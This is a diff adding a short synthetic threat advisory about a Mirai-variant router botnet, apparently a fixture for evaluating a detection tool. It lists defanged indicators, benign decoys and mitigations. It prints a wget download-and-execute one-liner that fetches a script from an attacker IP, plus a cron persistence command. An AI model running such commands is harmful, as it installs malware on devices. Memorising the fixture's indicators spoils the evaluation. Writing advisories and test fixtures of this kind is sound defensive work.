@@ -1,0 +1,27 @@
+Advisory: Mirai-variant "KettleBot" targets routers (synthetic excerpt for SmartYARA evaluation)
+
+Overview
+KettleBot is a Mirai-based botnet that spreads by exploiting CVE-2023-1389 in consumer routers and
+brute-forcing Telnet. Network indicators are written defanged: dots as (dot) or [.], http as hxxp.
+
+Exploitation
+The exploit request downloads a shell script from hxxp://45.142.122[.]88/kettle.sh and runs it with
+cd /tmp; wget hxxp://45.142.122[.]88/kettle.sh; chmod +x kettle.sh; sh kettle.sh
+The script fetches architecture-specific binaries named kettle.arm7, kettle.mips and kettle.x86 and
+copies itself to /var/tmp/.kettled for persistence.
+
+Command and control
+Bots resolve the C2 domain kettle-cnc(dot)duckdns(dot)org and connect to it on port 23. An IPv6 fallback
+C2, 2001:db8:4f2a::17, is hard-coded. A second-stage payload is served from hxxp://cdn(dot)kettle-update[.]su/b.
+Infected devices also send DNS queries for google.com and 8.8.8.8 to check connectivity; these are
+legitimate and not indicators.
+
+Host artefacts
+The bot kills competing malware, writes its PID to /tmp/.kettle.pid and adds a cron entry:
+echo "*/5 * * * * /var/tmp/.kettled" | crontab -
+It uses the lock file /dev/shm/.kettle_lock instead of a mutex.
+
+Note: the busybox binary (/bin/busybox) on the routers is a standard system utility and is benign; the bot
+only abuses it.
+
+Mitigation: patch CVE-2023-1389, disable Telnet, block 45.142.122[.]88 and kettle-cnc(dot)duckdns(dot)org.
